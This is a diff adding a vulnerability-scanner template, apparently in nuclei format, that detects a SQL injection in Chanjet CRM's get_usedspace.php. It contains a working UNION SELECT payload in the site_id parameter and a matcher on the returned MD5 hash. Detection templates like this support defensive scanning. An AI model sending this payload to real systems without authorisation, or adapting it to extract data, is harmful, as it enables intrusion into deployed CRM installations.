@@ -1,0 +1,30 @@
+id: chanjet-crm-sqli
+name: Chanjet CRM - SQL Injection
+author: luckying1314@139.com
+severity: high
+description: SQL injection exists in the Chanjet CRM get_usedspace.php, and sensitive information can be obtained through the vulnerability.
+tags:
+- sqli
+- chanjet
+- crm
+- nuclei
+references:
+- https://www.chanjet.com/
+info:
+  cwe-id: CWE-89
+  imported-from: nuclei
+variables:
+  num: '999999999'
+requests:
+- method: GET
+  path:
+  - /webservice/get_usedspace.php?site_id=-1%20and%201=2%20union%20all%20select%20(md5(999999999))
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - <result>c8c605999f3d8352d7bb792cf3fdb25b
+  - type: status
+    status:
+    - 200
